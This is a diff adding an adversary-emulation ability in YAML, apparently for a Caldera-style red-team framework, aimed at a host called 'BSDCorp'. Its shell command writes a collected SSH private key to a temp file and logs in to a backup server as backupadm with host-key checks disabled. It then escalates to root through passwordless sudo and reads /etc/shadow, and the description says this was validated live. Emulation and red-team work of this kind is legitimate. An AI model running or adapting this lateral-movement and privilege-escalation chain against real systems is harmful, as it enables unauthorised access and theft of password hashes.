@@ -1,0 +1,14 @@
+- id: 7c3e1a90-1b2c-4d3e-8f40-000000000006
+  name: BSDCorp - Lateral SSH backup + root (sudo)
+  description: >
+    Grava a chave coletada e autentica como backupadm no servidor-backup; sudo -n (NOPASSWD)
+    eleva a root e le /etc/shadow como prova. Validado ao vivo.
+  tactic: lateral-movement
+  technique:
+    attack_id: T1021.004
+    name: "Remote Services: SSH"
+  platforms:
+    linux:
+      sh:
+        command: |
+          K=$(mktemp); echo '#{bsdcorp.ssh.privatekey}' | base64 -d > "$K"; chmod 600 "$K"; ssh -i "$K" -o IdentitiesOnly=yes -o PasswordAuthentication=no -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=8 -o LogLevel=ERROR backupadm@172.19.0.5 'echo ACESSO_BACKUP; id; echo == sudo-NOPASSWD ==; sudo -n id; echo == prova-root /etc/shadow ==; sudo -n head -3 /etc/shadow'; RC=$?; rm -f "$K"; exit $RC
